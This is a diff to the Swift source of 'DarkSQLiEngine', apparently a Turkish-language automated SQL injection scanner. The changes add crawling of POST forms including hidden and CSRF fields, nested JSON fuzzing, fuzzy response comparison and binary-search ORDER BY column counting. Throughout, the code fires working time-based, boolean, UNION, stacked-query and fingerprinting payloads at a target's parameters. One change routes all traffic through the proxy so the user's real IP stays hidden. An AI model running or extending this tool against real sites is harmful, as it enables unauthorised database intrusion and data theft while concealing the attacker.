@@ -124,6 +124,10 @@ struct SQLiEnjeksiyonNoktasi {
     let tur: SQLiNoktaTuru
     let orijinalDeger: String
     var kaynakSayfa: String = "" // crawl ile bulunan ek sayfalar için
+    /// Aynı form/JSON bağlamındaki DİĞER alanların varsayılan değerleri (crawl ile bulunan formlarda
+    /// gizli/CSRF alanları dahil doğru gönderim için kullanılır). Bu alan fuzz EDİLMEZ, sadece
+    /// isteğe eşlik eder.
+    var kardesAlanlar: [String: String] = [:]
 }
 
 struct SQLiHedefYapilandirma {
@@ -140,10 +144,8 @@ struct SQLiHedefYapilandirma {
     var proxy: SQLiProxyYapilandirma = .devreDisi
     var noktaEszamanlilik: Int = 3
     var otoCerezYakala: Bool = true
-    // Yeni: site tarama (crawl)
     var crawlEtkin: Bool = false
     var azamiCrawlSayfa: Int = 15
-    // Yeni: ikinci dereceden (second-order) izleme için takip URL'si (opsiyonel)
     var takipURL: String = ""
 }
 
@@ -157,6 +159,72 @@ struct SQLiFinding: Identifiable {
     let dbms: String?
     let payload: String
     var nokta: SQLiEnjeksiyonNoktasi? = nil
+}
+
+// MARK: - JSON yol ayrıştırma (iç içe alanlar için)
+
+private enum JSONYolParcasi {
+    case anahtar(String)
+    case indeks(Int)
+}
+
+private func jsonYoluAyristir(_ yol: String) -> [JSONYolParcasi] {
+    var sonuc: [JSONYolParcasi] = []
+    var mevcutAnahtar = ""
+    var i = yol.startIndex
+    while i < yol.endIndex {
+        let ch = yol[i]
+        if ch == "." {
+            if !mevcutAnahtar.isEmpty { sonuc.append(.anahtar(mevcutAnahtar)); mevcutAnahtar = "" }
+        } else if ch == "[" {
+            if !mevcutAnahtar.isEmpty { sonuc.append(.anahtar(mevcutAnahtar)); mevcutAnahtar = "" }
+            if let kapanis = yol[i...].firstIndex(of: "]") {
+                let indeksMetni = yol[yol.index(after: i)..<kapanis]
+                if let indeks = Int(indeksMetni) { sonuc.append(.indeks(indeks)) }
+                i = kapanis
+            }
+        } else {
+            mevcutAnahtar.append(ch)
+        }
+        i = yol.index(after: i)
+    }
+    if !mevcutAnahtar.isEmpty { sonuc.append(.anahtar(mevcutAnahtar)) }
+    return sonuc
+}
+
+/// JSON ağacında belirtilen yola (örn. "user.id" veya "items[0].ad") bir değer yazar.
+/// Sadece mevcut yapraklara (var olan anahtar/indeks) yazar; yeni anahtar oluşturmaz.
+private func jsonYolundaDegerAta(_ kok: inout Any, yol: [JSONYolParcasi], yeniDeger: Any) -> Bool {
+    guard !yol.isEmpty else { return false }
+    if yol.count == 1 {
+        switch yol[0] {
+        case .anahtar(let anahtar):
+            guard var sozluk = kok as? [String: Any], sozluk[anahtar] != nil else { return false }
+            sozluk[anahtar] = yeniDeger
+            kok = sozluk
+            return true
+        case .indeks(let indeks):
+            guard var dizi = kok as? [Any], indeks >= 0, indeks < dizi.count else { return false }
+            dizi[indeks] = yeniDeger
+            kok = dizi
+            return true
+        }
+    }
+    switch yol[0] {
+    case .anahtar(let anahtar):
+        guard var sozluk = kok as? [String: Any], var altDeger = sozluk[anahtar] else { return false }
+        guard jsonYolundaDegerAta(&altDeger, yol: Array(yol.dropFirst()), yeniDeger: yeniDeger) else { return false }
+        sozluk[anahtar] = altDeger
+        kok = sozluk
+        return true
+    case .indeks(let indeks):
+        guard var dizi = kok as? [Any], indeks >= 0, indeks < dizi.count else { return false }
+        var altDeger = dizi[indeks]
+        guard jsonYolundaDegerAta(&altDeger, yol: Array(yol.dropFirst()), yeniDeger: yeniDeger) else { return false }
+        dizi[indeks] = altDeger
+        kok = dizi
+        return true
+    }
 }
 
 // MARK: - Proxy kimlik doğrulama
@@ -198,7 +266,6 @@ actor DarkSQLiEngine {
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)"
     ]
 
-    // Genişletilmiş DBMS hata imzaları (DB2, Firebird, Access, Informix, Sybase eklendi)
     private let hataImzalari: [(desen: String, dbms: String)] = [
         ("sql syntax", "MySQL/MariaDB"),
         ("mysql_fetch", "MySQL"),
@@ -244,7 +311,6 @@ actor DarkSQLiEngine {
         ("Oracle", "' OR 1=DBMS_LOCK.SLEEP(6)-- -")
     ]
     private let zamanEsigiSaniye: Double = 5.0
-    private let zamanOlcumTekrari = 2
 
     private let dbmsFingerprintPayloadlari: [(dbms: String, payload: String)] = [
         ("MySQL/MariaDB", "' AND @@version IS NOT NULL-- -"),
@@ -270,17 +336,19 @@ actor DarkSQLiEngine {
         let yapi = URLSessionConfiguration.ephemeral
         yapi.timeoutIntervalForRequest = 20
 
-        var proxySozlugu: [AnyHashable: Any] = [:]
-        switch giris.tur {
-        case .http:
-            proxySozlugu["HTTPEnable"] = true
-            proxySozlugu["HTTPProxy"] = giris.host
-            proxySozlugu["HTTPPort"] = giris.port
-        case .https:
-            proxySozlugu["HTTPSEnable"] = true
-            proxySozlugu["HTTPSProxy"] = giris.host
-            proxySozlugu["HTTPSPort"] = giris.port
-        }
+        // ÖNEMLİ (güvenlik düzeltmesi): hem HTTP hem HTTPS için proxy'yi etkinleştiriyoruz.
+        // Eskiden sadece girişin şemasına (http:// / https://) göre tek taraf açılıyordu;
+        // bu durumda ör. "host:port" (şemasız) girilen bir proxy sadece HTTP sayılıyor ve
+        // https hedeflere giden istekler proxy'den geçmeden doğrudan gidip gerçek IP'yi
+        // sızdırabiliyordu. Artık proxy girişi ne olursa olsun her iki şema da kapsanıyor.
+        let proxySozlugu: [AnyHashable: Any] = [
+            "HTTPEnable": true,
+            "HTTPProxy": giris.host,
+            "HTTPPort": giris.port,
+            "HTTPSEnable": true,
+            "HTTPSProxy": giris.host,
+            "HTTPSPort": giris.port
+        ]
         yapi.connectionProxyDictionary = proxySozlugu
 
         let yeniOturum: URLSession
@@ -363,7 +431,31 @@ actor DarkSQLiEngine {
         }
     }
 
-    // MARK: - Site tarama (crawl) — sadece link/parametre keşfi, aynı domain
+    /// İki HTTP gövdesini karşılaştırır. Tam byte eşitliği yerine normalize edilmiş benzerlik
+    /// kullanır: rakamları tekilleştirir (zaman damgası/CSRF/rastgele ID gürültüsünü azaltmak
+    /// için), uzunluk oranına bakar ve baş/son örnekleri karşılaştırır. Bu, dinamik içerikli
+    /// sayfalarda byte-sayısı karşılaştırmasının kaçırdığı gerçek zafiyetleri yakalamaya yardımcı olur.
+    private func govdeBenzerMi(_ a: String, _ b: String) -> Bool {
+        if a == b { return true }
+        func normalize(_ s: String) -> String {
+            var sonuc = ""
+            sonuc.reserveCapacity(s.count)
+            for ch in s { sonuc.append(ch.isNumber ? "#" : ch) }
+            return sonuc
+        }
+        let na = normalize(a)
+        let nb = normalize(b)
+        if na == nb { return true }
+        let uzunlukOrani = Double(min(na.count, nb.count)) / Double(max(na.count, nb.count, 1))
+        guard uzunlukOrani >= 0.95 else { return false }
+        let ornekUzunluk = min(400, na.count, nb.count)
+        guard ornekUzunluk > 0 else { return true }
+        let basA = String(na.prefix(ornekUzunluk)); let basB = String(nb.prefix(ornekUzunluk))
+        let sonA = String(na.suffix(ornekUzunluk)); let sonB = String(nb.suffix(ornekUzunluk))
+        return basA == basB && sonA == sonB
+    }
+
+    // MARK: - Site tarama (crawl) — link + form keşfi, aynı domain
 
     private func sayfaHTMLGetir(_ url: URL, yapilandirma: SQLiHedefYapilandirma) async -> String? {
         guard let oturum = secilenOturum(yapilandirma.proxy) else { return nil }
@@ -391,32 +483,106 @@ actor DarkSQLiEngine {
         return sonuc
     }
 
-    /// Hedefle aynı host üzerinde, sorgu parametresi içeren sayfaları keşfeder.
-    /// Sadece tek seviye (derinlik 1) tarar; sayfa sayısı azamiSayfa ile sınırlıdır.
+    private func oznitelikDegeriCikar(_ etiket: String, isim: String) -> String? {
+        guard let desen = try? NSRegularExpression(pattern: "\\b\(isim)\\s*=\\s*[\"']([^\"']*)[\"']", options: .caseInsensitive) else { return nil }
+        let aralik = NSRange(etiket.startIndex..., in: etiket)
+        guard let eslesme = desen.firstMatch(in: etiket, range: aralik), eslesme.numberOfRanges == 2,
+              let r = Range(eslesme.range(at: 1), in: etiket) else { return nil }
+        return String(etiket[r])
+    }
+
+    /// Sayfadaki <form> bloklarını ayrıştırır: action/method ve <input> alanlarını (ad, değer,
+    /// fuzz edilip edilemeyeceği) çıkarır. select/textarea desteklenmiyor (bilinen sınırlama).
+    private func sayfadakiFormlariCikar(_ html: String, taban: URL)
+        -> [(aksiyonURL: URL, yontem: String, alanlar: [(ad: String, deger: String, fuzzlanabilir: Bool)])] {
+        var sonuc: [(aksiyonURL: URL, yontem: String, alanlar: [(ad: String, deger: String, fuzzlanabilir: Bool)])] = []
+        guard let formDeseni = try? NSRegularExpression(pattern: "<form\\b[^>]*>(.*?)</form>",
+                                                         options: [.caseInsensitive, .dotMatchesLineSeparators]) else { return sonuc }
+        let aralikTum = NSRange(html.startIndex..., in: html)
+        let formEslesmeleri = formDeseni.matches(in: html, range: aralikTum)
+
+        for eslesme in formEslesmeleri {
+            guard eslesme.numberOfRanges == 2,
+                  let acilisAraligi = Range(eslesme.range(at: 0), in: html),
+                  let govdeAraligi = Range(eslesme.range(at: 1), in: html) else { continue }
+            let tamBlok = String(html[acilisAraligi])
+            guard let acilisKapanis = tamBlok.firstIndex(of: ">") else { continue }
+            let acilisEtiketi = String(tamBlok[tamBlok.startIndex...acilisKapanis])
+            let formGovdesi = String(html[govdeAraligi])
+
+            let aksiyon = oznitelikDegeriCikar(acilisEtiketi, isim: "action") ?? ""
+            let yontem = (oznitelikDegeriCikar(acilisEtiketi, isim: "method") ?? "GET").uppercased()
+            guard let aksiyonURL = (aksiyon.isEmpty ? taban : URL(string: aksiyon, relativeTo: taban)?.absoluteURL) else { continue }
+
+            var alanlar: [(ad: String, deger: String, fuzzlanabilir: Bool)] = []
+            if let girisDeseni = try? NSRegularExpression(pattern: "<input\\b[^>]*>", options: .caseInsensitive) {
+                let aralikForm = NSRange(formGovdesi.startIndex..., in: formGovdesi)
+                for girisEslesme in girisDeseni.matches(in: formGovdesi, range: aralikForm) {
+                    guard let r = Range(girisEslesme.range, in: formGovdesi) else { continue }
+                    let girisEtiketi = String(formGovdesi[r])
+                    guard let ad = oznitelikDegeriCikar(girisEtiketi, isim: "name") else { continue }
+                    let turDegeri = oznitelikDegeriCikar(girisEtiketi, isim: "type")?.lowercased() ?? "text"
+                    guard turDegeri != "submit", turDegeri != "button", turDegeri != "reset",
+                          turDegeri != "file", turDegeri != "image" else { continue }
+                    let varsayilan = oznitelikDegeriCikar(girisEtiketi, isim: "value")
+                        ?? (turDegeri == "checkbox" || turDegeri == "radio" ? "" : "1")
+                    alanlar.append((ad: ad, deger: varsayilan, fuzzlanabilir: turDegeri != "hidden"))
+                }
+            }
+            guard !alanlar.isEmpty else { continue }
+            sonuc.append((aksiyonURL: aksiyonURL, yontem: yontem, alanlar: alanlar))
+        }
+        return sonuc
+    }
+
+    /// Hedefle aynı host üzerindeki sayfaları keşfeder: sorgu parametreli sayfaları ve POST
+    /// formlarındaki alanları döndürür. azamiSayfa sınırına kadar her link için sayfa HTML'i
+    /// indirilir (form keşfi için gerekli); bu yüzden crawl açıkken, önceki sürüme göre daha
+    /// fazla istek atılır — azami sayfa sayısı ile sınırlıdır.
     func siteyiTara(baslangicURL: String, azamiSayfa: Int, yapilandirma: SQLiHedefYapilandirma,
-                     ilerleme: @escaping (String) -> Void) async -> [String] {
-        guard let baslangic = URL(string: baslangicURL), let baslangicHost = baslangic.host else { return [] }
+                     ilerleme: @escaping (String) -> Void) async -> (parametreliSayfalar: [String], formNoktalari: [SQLiEnjeksiyonNoktasi]) {
+        guard let baslangic = URL(string: baslangicURL), let baslangicHost = baslangic.host else { return ([], []) }
         ilerleme("Site taranıyor (crawl)...")
 
-        guard let anaHTML = await sayfaHTMLGetir(baslangic, yapilandirma: yapilandirma) else { return [] }
+        guard let anaHTML = await sayfaHTMLGetir(baslangic, yapilandirma: yapilandirma) else { return ([], []) }
         let bulunanLinkler = sayfadakiLinkleriCikar(anaHTML, taban: baslangic)
 
         var gorulenler = Set<String>([baslangic.absoluteString])
         var sorguParametreliSayfalar: [String] = []
+        var formNoktalari: [SQLiEnjeksiyonNoktasi] = []
+
+        func formlariEkle(_ html: String, taban: URL) {
+            for form in sayfadakiFormlariCikar(html, taban: taban) {
+                guard form.yontem == "POST" else { continue } // GET formları query-item taramasıyla zaten kapsanıyor
+                let tumAlanlar = Dictionary(uniqueKeysWithValues: form.alanlar.map { ($0.ad, $0.deger) })
+                for alan in form.alanlar where alan.fuzzlanabilir {
+                    formNoktalari.append(SQLiEnjeksiyonNoktasi(ad: alan.ad, tur: .post, orijinalDeger: alan.deger,
+                                                                kaynakSayfa: form.aksiyonURL.absoluteString,
+                                                                kardesAlanlar: tumAlanlar))
+                }
+            }
+        }
+
+        formlariEkle(anaHTML, taban: baslangic)
 
         for link in bulunanLinkler {
             if sorguParametreliSayfalar.count >= azamiSayfa { break }
             guard link.host == baslangicHost else { continue }
             guard !gorulenler.contains(link.absoluteString) else { continue }
             gorulenler.insert(link.absoluteString)
+
             if let bilesenler = URLComponents(url: link, resolvingAgainstBaseURL: false),
                let sorgular = bilesenler.queryItems, !sorgular.isEmpty {
                 sorguParametreliSayfalar.append(link.absoluteString)
             }
+
+            if let html = await sayfaHTMLGetir(link, yapilandirma: yapilandirma) {
+                formlariEkle(html, taban: link)
+            }
         }
 
-        ilerleme("Crawl tamamlandı: \(sorguParametreliSayfalar.count) parametreli sayfa bulundu.")
-        return sorguParametreliSayfalar
+        ilerleme("Crawl tamamlandı: \(sorguParametreliSayfalar.count) parametreli sayfa, \(formNoktalari.count) form alanı bulundu.")
+        return (sorguParametreliSayfalar, formNoktalari)
     }
 
     // MARK: - Ana akış
@@ -492,17 +658,17 @@ actor DarkSQLiEngine {
             noktalar.append(contentsOf: xmlAlanlariniCikar(yapilandirma.xmlGovdesi))
         }
 
-        // Crawl: ek sayfalardaki GET parametrelerini de nokta listesine ekle
         if yapilandirma.crawlEtkin {
-            let bulunanSayfalar = await siteyiTara(baslangicURL: yapilandirma.urlMetni,
-                                                    azamiSayfa: yapilandirma.azamiCrawlSayfa,
-                                                    yapilandirma: yapilandirma, ilerleme: ilerleme)
-            for sayfaURL in bulunanSayfalar {
+            let crawlSonucu = await siteyiTara(baslangicURL: yapilandirma.urlMetni,
+                                                azamiSayfa: yapilandirma.azamiCrawlSayfa,
+                                                yapilandirma: yapilandirma, ilerleme: ilerleme)
+            for sayfaURL in crawlSonucu.parametreliSayfalar {
                 guard let bilesenler = URLComponents(string: sayfaURL), let sorgular = bilesenler.queryItems else { continue }
                 for s in sorgular {
                     noktalar.append(SQLiEnjeksiyonNoktasi(ad: s.name, tur: .get, orijinalDeger: s.value ?? "1", kaynakSayfa: sayfaURL))
                 }
             }
+            noktalar.append(contentsOf: crawlSonucu.formNoktalari)
         }
 
         guard !noktalar.isEmpty else { return bulgular }
@@ -534,8 +700,6 @@ actor DarkSQLiEngine {
                     ilerleme("Test ediliyor (\(nokta.tur.rawValue)): \(nokta.ad)")
                     var bulgu = await self.noktayiTestEt(nokta: nokta, temelBilesenler: noktaBilesenler, yapilandirma: yapilandirma)
 
-                    // İkinci dereceden (second-order) izleme: takipURL verilmişse, bulgu bulunmasa bile
-                    // bir izleme denemesi yap (sadece yansıma kontrolü, veri çekilmez).
                     if bulgu == nil, !yapilandirma.takipURL.isEmpty {
                         bulgu = await self.ikinciDereceTestEt(nokta: nokta, temelBilesenler: noktaBilesenler, yapilandirma: yapilandirma)
                     }
@@ -577,12 +741,32 @@ actor DarkSQLiEngine {
 
     // MARK: - JSON / XML alan çıkarımı
 
+    /// JSON gövdesindeki tüm alanları (iç içe nesne/diziler dahil) nokta işaretli yollara
+    /// düzleştirir: "user.id", "items[0].ad" gibi. Sadece string/sayı yapraklar test edilir.
     private func jsonAlanlariniCikar(_ govde: String) -> [SQLiEnjeksiyonNoktasi] {
         guard let veri = govde.data(using: .utf8),
-              let nesne = try? JSONSerialization.jsonObject(with: veri) as? [String: Any] else { return [] }
-        return nesne.compactMap { anahtar, deger in
-            guard let metinDeger = deger as? String ?? (deger as? NSNumber)?.stringValue else { return nil }
-            return SQLiEnjeksiyonNoktasi(ad: anahtar, tur: .json, orijinalDeger: metinDeger)
+              let kok = try? JSONSerialization.jsonObject(with: veri) else { return [] }
+        var sonuc: [SQLiEnjeksiyonNoktasi] = []
+        duzlestirVeTopla(kok, yol: "", sonuc: &sonuc)
+        return sonuc
+    }
+
+    private func duzlestirVeTopla(_ deger: Any, yol: String, sonuc: inout [SQLiEnjeksiyonNoktasi]) {
+        if let sozluk = deger as? [String: Any] {
+            for (anahtar, altDeger) in sozluk {
+                let yeniYol = yol.isEmpty ? anahtar : "\(yol).\(anahtar)"
+                duzlestirVeTopla(altDeger, yol: yeniYol, sonuc: &sonuc)
+            }
+        } else if let dizi = deger as? [Any] {
+            for (i, altDeger) in dizi.enumerated() {
+                duzlestirVeTopla(altDeger, yol: "\(yol)[\(i)]", sonuc: &sonuc)
+            }
+        } else if let metin = deger as? String {
+            guard !yol.isEmpty else { return }
+            sonuc.append(SQLiEnjeksiyonNoktasi(ad: yol, tur: .json, orijinalDeger: metin))
+        } else if let sayi = deger as? NSNumber {
+            guard !yol.isEmpty else { return }
+            sonuc.append(SQLiEnjeksiyonNoktasi(ad: yol, tur: .json, orijinalDeger: sayi.stringValue))
         }
     }
 
@@ -663,8 +847,6 @@ actor DarkSQLiEngine {
         }
     }
 
-    /// Hata gövdesinden kaba bir sürüm bilgisi çıkarmaya çalışır (yalnızca bilgi amaçlı,
-    /// komut çalıştırma veya veri çekme içermez).
     private func surumBilgisiCikar(govde: String, dbmsAnahtarKelime: String) -> String? {
         let kucuk = govde.lowercased()
         guard let anahtarAraligi = kucuk.range(of: dbmsAnahtarKelime) else { return nil }
@@ -691,50 +873,41 @@ actor DarkSQLiEngine {
             durumKoduIzle(sonuc.durumKodu)
             return (sonuc.govde, sonuc.durumKodu)
         }
-        func sureOlc(_ istek: URLRequest?) async -> TimeInterval? {
-            await yanitSuresi(istek, yapilandirma: yapilandirma)
-        }
 
         if let bulgu = await hataTabanliTestEt(nokta: nokta, temelBilesenler: temelBilesenler, yapilandirma: yapilandirma) {
             var b = bulgu; b.nokta = nokta; return b
         }
         if Task.isCancelled { return nil }
 
-        var toplamSure: TimeInterval = 0
-        var basariliOlcum = 0
-        for _ in 0..<zamanOlcumTekrari {
+        // TEK bir "taban" isteği: hem gövde karşılaştırması (boolean/UNION) hem de zaman ölçümü
+        // için temel değer olarak kullanılır — eskiden ayrı ayrı 3 istek atılıyordu.
+        guard let temel = await temelOlcumYap(istekUret(nokta.orijinalDeger), yapilandirma: yapilandirma) else { return nil }
+        durumKoduIzle(temel.durumKodu)
+        let taban = (govde: temel.govde, durumKodu: temel.durumKodu)
+
+        for zp in zamanPayloadlari {
             if Task.isCancelled { return nil }
-            if let s = await sureOlc(istekUret(nokta.orijinalDeger)) { toplamSure += s; basariliOlcum += 1 }
-        }
-        if basariliOlcum > 0 {
-            let temelSure = toplamSure / Double(basariliOlcum)
-            for zp in zamanPayloadlari {
-                if Task.isCancelled { return nil }
-                guard let istek = istekUret(nokta.orijinalDeger + zp.payload) else { continue }
-                let sure = await sureOlc(istek) ?? 0
-                if sure - temelSure >= zamanEsigiSaniye {
-                    var b = SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
-                                         tip: "Time-based kör SQL Injection",
-                                         detay: "Gecikme: \(String(format: "%.1f", sure))sn (temel: \(String(format: "%.1f", temelSure))sn)",
-                                         risk: "Yüksek", dbms: zp.dbms, payload: zp.payload)
-                    b.nokta = nokta
-                    return b
-                }
+            guard let istek = istekUret(nokta.orijinalDeger + zp.payload) else { continue }
+            let sure = await yanitSuresi(istek, yapilandirma: yapilandirma) ?? 0
+            if sure - temel.sure >= zamanEsigiSaniye {
+                var b = SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
+                                     tip: "Time-based kör SQL Injection",
+                                     detay: "Gecikme: \(String(format: "%.1f", sure))sn (temel: \(String(format: "%.1f", temel.sure))sn)",
+                                     risk: "Yüksek", dbms: zp.dbms, payload: zp.payload)
+                b.nokta = nokta
+                return b
             }
         }
         if Task.isCancelled { return nil }
 
-        let taban = await gonder(istekUret(nokta.orijinalDeger))
-
-        if let taban,
-           let normal2 = await gonder(istekUret(nokta.orijinalDeger)),
-           taban.govde.count == normal2.govde.count,
-           let dogru = await gonder(istekUret(nokta.orijinalDeger + "' AND '1'='1")),
+        if let dogru = await gonder(istekUret(nokta.orijinalDeger + "' AND '1'='1")),
            let yanlis = await gonder(istekUret(nokta.orijinalDeger + "' AND '1'='2")) {
-            if dogru.govde.count == taban.govde.count && yanlis.govde.count != taban.govde.count {
+            let dogruAyni = govdeBenzerMi(dogru.govde, taban.govde)
+            let yanlisAyni = govdeBenzerMi(yanlis.govde, taban.govde)
+            if dogruAyni && !yanlisAyni {
                 var b = SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
                                      tip: "Boolean-based kör SQL Injection",
-                                     detay: "Doğru koşul normalle aynı (\(dogru.govde.count) bayt), yanlış koşul farklı (\(yanlis.govde.count) bayt)",
+                                     detay: "Doğru koşul tabanla benzer, yanlış koşul farklı yanıt döndürdü",
                                      risk: "Orta", dbms: nil, payload: "' AND '1'='1' / '1'='2'")
                 b.nokta = nokta
                 return b
@@ -744,23 +917,22 @@ actor DarkSQLiEngine {
 
         guard yapilandirma.siddet != .hafif else { return nil }
 
-        if let taban {
-            // ORDER BY ile daha isabetli sütun sayısı tespiti (kör UNION denemesinden önce)
-            if let sutunSayisi = await orderBySutunSayisiBul(istekUret: istekUret, gonder: gonder, taban: taban) {
-                let nullListesi = Array(repeating: "NULL", count: sutunSayisi).joined(separator: ",")
-                let payload = "' UNION SELECT \(nullListesi)-- -"
-                if let istek = istekUret(nokta.orijinalDeger + payload), let sonuc = await gonder(istek),
-                   hataImzasiVarMi(sonuc.govde) == nil, sonuc.durumKodu == 200, taban.govde != sonuc.govde {
-                    var b = SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
-                                         tip: "UNION-based SQL Injection (ORDER BY ile doğrulandı)",
-                                         detay: "ORDER BY ile tespit edilen sütun sayısı: \(sutunSayisi)",
-                                         risk: "Yüksek", dbms: nil, payload: payload)
-                    b.nokta = nokta
-                    return b
-                }
+        if let sutunSayisi = await orderBySutunSayisiBul(istekUret: istekUret, gonder: gonder) {
+            let nullListesi = Array(repeating: "NULL", count: sutunSayisi).joined(separator: ",")
+            let payload = "' UNION SELECT \(nullListesi)-- -"
+            if let istek = istekUret(nokta.orijinalDeger + payload), let sonuc = await gonder(istek),
+               hataImzasiVarMi(sonuc.govde) == nil, sonuc.durumKodu == 200, !govdeBenzerMi(taban.govde, sonuc.govde) {
+                var b = SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
+                                     tip: "UNION-based SQL Injection (ORDER BY ile doğrulandı)",
+                                     detay: "ORDER BY ile tespit edilen sütun sayısı: \(sutunSayisi)",
+                                     risk: "Yüksek", dbms: nil, payload: payload)
+                b.nokta = nokta
+                return b
             }
-
-            // ORDER BY sonuç vermezse eski kör UNION denemesine geri dön (yedek yöntem)
+            // Sütun sayısı bulundu ama UNION doğrulanamadı: gereksiz tekrar denemeye girmiyoruz.
+        } else {
+            // ORDER BY tekniği tamamen başarısız olduysa (ör. sunucu her zaman farklı davranıyor),
+            // eski kör UNION denemesine (yedek yöntem) geri dön.
             for sutunSayisi in 1...6 {
                 if Task.isCancelled { return nil }
                 let nullListesi = Array(repeating: "NULL", count: sutunSayisi).joined(separator: ",")
@@ -768,7 +940,7 @@ actor DarkSQLiEngine {
                 guard let istek = istekUret(nokta.orijinalDeger + payload) else { continue }
                 guard let sonuc = await gonder(istek) else { continue }
                 guard hataImzasiVarMi(sonuc.govde) == nil, sonuc.durumKodu == 200 else { continue }
-                if taban.govde != sonuc.govde {
+                if !govdeBenzerMi(taban.govde, sonuc.govde) {
                     var b = SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
                                          tip: "Olası UNION-based SQL Injection",
                                          detay: "Sütun sayısı uyumu: \(sutunSayisi), hata vermeden yanıt değişti",
@@ -781,31 +953,29 @@ actor DarkSQLiEngine {
 
         guard yapilandirma.siddet == .agresif else { return nil }
 
-        if let taban {
-            let stackedPayload = "'; SELECT 1-- -"
-            if let istek = istekUret(nokta.orijinalDeger + stackedPayload),
-               let sonuc = await gonder(istek),
-               sonuc.durumKodu == 200, sonuc.govde != taban.govde, hataImzasiVarMi(sonuc.govde) == nil {
+        let stackedPayload = "'; SELECT 1-- -"
+        if let istek = istekUret(nokta.orijinalDeger + stackedPayload),
+           let sonuc = await gonder(istek),
+           sonuc.durumKodu == 200, !govdeBenzerMi(sonuc.govde, taban.govde), hataImzasiVarMi(sonuc.govde) == nil {
+            var b = SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
+                                 tip: "Olası Stacked Queries desteği",
+                                 detay: "İkinci ifade hata vermeden işlendi gibi görünüyor",
+                                 risk: "Orta", dbms: nil, payload: stackedPayload)
+            b.nokta = nokta
+            return b
+        }
+
+        for aday in dbmsFingerprintPayloadlari {
+            if Task.isCancelled { return nil }
+            guard let istek = istekUret(nokta.orijinalDeger + aday.payload),
+                  let sonuc = await gonder(istek) else { continue }
+            if sonuc.durumKodu == 200 && govdeBenzerMi(sonuc.govde, taban.govde) {
                 var b = SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
-                                     tip: "Olası Stacked Queries desteği",
-                                     detay: "İkinci ifade hata vermeden işlendi gibi görünüyor",
-                                     risk: "Orta", dbms: nil, payload: stackedPayload)
+                                     tip: "DBMS Fingerprint (olası)",
+                                     detay: "\(aday.dbms) söz dizimi hata vermeden kabul edildi",
+                                     risk: "Düşük", dbms: aday.dbms, payload: aday.payload)
                 b.nokta = nokta
                 return b
-            }
-
-            for aday in dbmsFingerprintPayloadlari {
-                if Task.isCancelled { return nil }
-                guard let istek = istekUret(nokta.orijinalDeger + aday.payload),
-                      let sonuc = await gonder(istek) else { continue }
-                if sonuc.durumKodu == 200 && sonuc.govde == taban.govde {
-                    var b = SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
-                                         tip: "DBMS Fingerprint (olası)",
-                                         detay: "\(aday.dbms) söz dizimi hata vermeden kabul edildi",
-                                         risk: "Düşük", dbms: aday.dbms, payload: aday.payload)
-                    b.nokta = nokta
-                    return b
-                }
             }
         }
 
@@ -819,23 +989,42 @@ actor DarkSQLiEngine {
         return nil
     }
 
-    /// ORDER BY N-- ile artan sırayla dener; hata imzası veya HTTP 500 görülen ilk N'den
-    /// bir öncekini sütun sayısı olarak döndürür. Bulamazsa nil döner (eski yöntem devreye girer).
+    /// Sütun sayısını ikili arama (binary search) ile bulur: eskiden 1...10 doğrusal denenirken
+    /// artık ~4-5 istekte sonuca varılıyor. 15'e kadar sütun destekleniyor (artış).
     private func orderBySutunSayisiBul(istekUret: (String) -> URLRequest?,
-                                        gonder: (URLRequest?) async -> (govde: String, durumKodu: Int)?,
-                                        taban: (govde: String, durumKodu: Int)) async -> Int? {
-        var oncekiBasarili = 0
-        for n in 1...10 {
-            if Task.isCancelled { return nil }
+                                        gonder: (URLRequest?) async -> (govde: String, durumKodu: Int)?) async -> Int? {
+        let azamiSutun = 15
+
+        func basariliMi(_ n: Int) async -> Bool? {
             guard let istek = istekUret("1' ORDER BY \(n)-- -") else { return nil }
             guard let sonuc = await gonder(istek) else { return nil }
             let hataliMi = hataImzasiVarMi(sonuc.govde) != nil || sonuc.durumKodu == 500
-            if hataliMi {
-                return oncekiBasarili > 0 ? oncekiBasarili : nil
-            }
-            oncekiBasarili = n
+            return !hataliMi
         }
-        return nil
+
+        guard let altSinirBasarili = await basariliMi(1), altSinirBasarili else { return nil }
+        guard let ustSinirBasarili = await basariliMi(azamiSutun) else { return nil }
+        if ustSinirBasarili {
+            // azamiSutun'dan fazla sütun olabilir, bu teknikle güvenilir sınır bulunamıyor.
+            return nil
+        }
+
+        var alt = 1
+        var ust = azamiSutun
+        var sonBasarili = 1
+
+        while alt < ust {
+            if Task.isCancelled { return sonBasarili }
+            let orta = (alt + ust + 1) / 2
+            guard let basarili = await basariliMi(orta) else { return sonBasarili }
+            if basarili {
+                alt = orta
+                sonBasarili = orta
+            } else {
+                ust = orta - 1
+            }
+        }
+        return sonBasarili
     }
 
     // MARK: - NoSQL injection testi (JSON alanları için)
@@ -870,10 +1059,11 @@ actor DarkSQLiEngine {
 
     private func jsonAlaniNoSqlDegeriyleGuncelle(_ govde: String, anahtar: String, deger: Any) -> String? {
         guard let veri = govde.data(using: .utf8),
-              var nesne = try? JSONSerialization.jsonObject(with: veri) as? [String: Any] else { return nil }
-        nesne[anahtar] = deger
-        guard JSONSerialization.isValidJSONObject(nesne),
-              let yeniVeri = try? JSONSerialization.data(withJSONObject: nesne),
+              var kok = try? JSONSerialization.jsonObject(with: veri) else { return nil }
+        let yol = jsonYoluAyristir(anahtar)
+        guard jsonYolundaDegerAta(&kok, yol: yol, yeniDeger: deger) else { return nil }
+        guard JSONSerialization.isValidJSONObject(kok),
+              let yeniVeri = try? JSONSerialization.data(withJSONObject: kok),
               let yeniMetin = String(data: yeniVeri, encoding: .utf8) else { return nil }
         return yeniMetin
     }
@@ -883,7 +1073,12 @@ actor DarkSQLiEngine {
     private func istekUretVeDoldur(nokta: SQLiEnjeksiyonNoktasi, yeniDeger: String,
                                     temelBilesenler: URLComponents, yapilandirma: SQLiHedefYapilandirma) -> URLRequest? {
         var bilesenler = temelBilesenler
-        var postAlanlari = yapilandirma.postAlanlari
